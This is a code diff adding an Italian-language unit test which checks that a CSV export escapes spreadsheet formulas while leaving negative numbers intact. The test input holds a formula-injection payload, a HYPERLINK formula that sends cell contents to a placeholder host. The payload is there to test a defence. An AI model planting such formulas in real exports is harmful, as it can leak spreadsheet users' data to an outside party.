@@ -76,6 +76,17 @@ describe('serviziInCsv', () => {
     expect(csv.slice(1).split('\r\n')[1]).toBe('11/11/2026;;;;;2;;;;;"Prima riga\nseconda; con ""virgolette""";;7;;"a;b"')
   })
 
+  it('neutralizza le formule di Excel ma lascia i numeri negativi', () => {
+    const csv = serviziInCsv(
+      [riga({ descrizione: '=HYPERLINK("https://x.example/?"&A1;"clic")', campi: { note: '@SUM(1)' }, ospedale: '-5' })],
+      campi,
+    )
+    const celle = csv.slice(1).split('\r\n')[1]
+    expect(celle).toContain(`"'=HYPERLINK(""https://x.example/?""&A1;""clic"")"`)
+    expect(celle).toContain("'@SUM(1)")
+    expect(celle).toContain(';-5;')
+  })
+
   it('tabella orari: una colonna per riga dell’elenco', () => {
     const tabella = campo({
       id: 'orari',
